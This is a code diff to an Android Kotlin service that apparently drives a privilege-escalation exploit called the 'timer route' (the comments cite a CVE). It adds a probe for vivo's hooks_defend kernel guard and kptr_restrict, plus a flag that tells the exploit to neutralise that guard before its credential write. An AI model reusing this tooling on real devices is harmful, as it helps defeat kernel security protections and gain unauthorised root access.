@@ -329,6 +329,37 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
     }
 
     /**
+     * Pre-flight probe for the timer route's vivo hooks_defend neutraliser.
+     * Runs as shell uid (the same domain the timer parent uses): checks
+     * `/proc/modules` / `/sys/module/hooks_defend` and reads
+     * `/proc/sys/kernel/kptr_restrict`. Returns a one-line answer; never
+     * throws.
+     */
+    override fun probeGuardRuntime(): String {
+        if (Process.myUid() != Process.SHELL_UID) {
+            return "guard=unknown kptr_restrict=unreadable"
+        }
+        val modules = runCatching { File("/proc/modules").readText() }.getOrNull()
+        val sysfs = File("/sys/module/hooks_defend").exists()
+        val present: Boolean? = when {
+            modules != null -> modules.lineSequence().any {
+                it.substringBefore(' ').trim() == "hooks_defend"
+            } || sysfs
+            sysfs -> true
+            else -> null
+        }
+        val kptr = runCatching {
+            File("/proc/sys/kernel/kptr_restrict").readText().trim().toIntOrNull()
+        }.getOrNull()
+        val guard = when (present) {
+            true -> "present"
+            false -> "absent"
+            null -> "unknown"
+        }
+        return "guard=$guard kptr_restrict=${kptr?.toString() ?: "unreadable"}"
+    }
+
+    /**
      * The timer route (CVE-2026-98260). The tool is a standalone static
      * executable shipped as `libtimer.so`; it is copied out, given the
      * canonical profile document, and run as the shell. The endgame is
@@ -478,6 +509,12 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
              * shared vr.ko tag-clear policy before its credential write. */
             argv += "--vr-tag-clear"
             argv += vrTagClear.ifBlank { "auto" }
+            /* vivo OriginOS 7 hooks_defend neutralisation: the timer's auto
+             * mode checks /proc/modules for hooks_defend and its bsp_security
+             * gate words, enabling the offset-free neutraliser only on a
+             * device that actually carries an armed guard.  Other devices
+             * keep the unchanged path. */
+            argv += "--guard-neutralise=auto"
             argv += "--verdict-stderr"
             argv += mode
             callback.onLog("<b> starting timer: ${argv.joinToString(" ")}")
